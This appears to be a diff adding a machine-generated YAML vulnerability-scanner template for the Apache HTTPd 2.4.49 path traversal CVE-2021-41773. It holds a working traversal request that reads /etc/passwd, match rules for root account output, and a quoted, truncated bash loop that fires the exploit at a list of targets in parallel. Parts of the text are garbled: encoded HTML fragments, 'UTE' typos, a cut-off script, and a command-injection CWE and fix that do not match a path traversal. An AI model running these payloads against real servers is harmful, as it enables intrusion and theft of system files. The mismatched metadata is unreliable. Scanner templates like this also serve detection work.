@@ -1,0 +1,95 @@
+Id:
+VulnIde: 'vuln-Tss-5451'
+Name: 'Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）'
+CVEId: 'CVE-2021-41773'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2021-41773-Apache-RCE%3Cbr%3E
+  在对Apache HTTP服务器2.4.49中的路径规范化进行的更改中发现了缺陷。攻击者可以使用路径穿越攻击将URL映射到由类别名指令配置的目录之外的文件。如果这些目录之外的文件不受通常默认配置“要求所有拒绝”的保护，则这些请求可以成功。如果还为这些别名路径启用CGI脚本，则可以允许远程代码执行。众所周知，这个问题会在野外被利用。此问题仅影响Apache 2.4.49，而不影响早期版本。发现Apache HTTP服务器2.4.50中的修复不完整，请参阅UTE-2021-42013。%3C/p%3E
+  %3Cp%3E用途：。/ exploit.sh%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2021-41773-Apache-RCE
+  A flaw was found in a change made to path normalization in Apache HTTP Server 2.4.49. An attacker could use a path traversal attack to map URLs to files outside the directories configured by Alias-like directives. If files outside of these directories are not protected by the usual default configuration "require all denied", these requests can succeed. If CGI scripts are also enabled for these aliased pathes, this could allow for remote code execution. This issue is known to be exploited in the wild. This issue only affects Apache 2.4.49 and not earlier versions. The fix in Apache HTTP Server 2.4.50 was found to be incomplete, see CVE-2021-42013.
+  use: ./exploit.sh
+  #!/bin/bash
+  clear
+  cat targets.txt | parallel -j12 'request=$(timeout 10 curl -sk --path-as-is "https://{}/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9293）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109293
+  https://github.com/pwn3z/CVE-2021-41773-Apache-RCE
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）
+    Description: |
+      【语料描述】Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2021-41773-Apache-RCE%3Cbr%3E
+      在对Apache HTTP服务器2.4.49中的路径规范化进行的更改中发现了缺陷。攻击者可以使用路径穿越攻击将URL映射到由类别名指令配置的目录之外的文件。如果这些目录之外的文件不受通常默认配置“要求所有拒绝”的保护，则这些请求可以成功。如果还为这些别名路径启用CGI脚本，则可以允许远程代码执行。众所周知，这个问题会在野外被利用。此问题仅影响Apache 2.4.49，而不影响早期版本。发现Apache HTTP服务器2.4.50中的修复不完整，请参阅UTE-2021-42013。%3C/p%3E
+      %3Cp%3E用途：。/ exploit.sh%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2021-41773-Apache-RCE
+      A flaw was found in a change made to path normalization in Apache HTTP Server 2.4.49. An attacker could use a path traversal attack to map URLs to files outside the directories configured by Alias-like directives. If files outside of these directories are not protected by the usual default configuration "require all denied", these requests can succeed. If CGI scripts are also enabled for these aliased pathes, this could allow for remote code execution. This issue is known to be exploited in the wild. This issue only affects Apache 2.4.49 and not earlier versions. The fix in Apache HTTP Server 2.4.50 was found to be incomplete, see CVE-2021-42013.
+      use: ./exploit.sh
+      #!/bin/bash
+      clear
+      cat targets.txt | parallel -j12 'request=$(timeout 10 curl -sk --path-as-is "https://{}/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9293）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9293)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9293). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
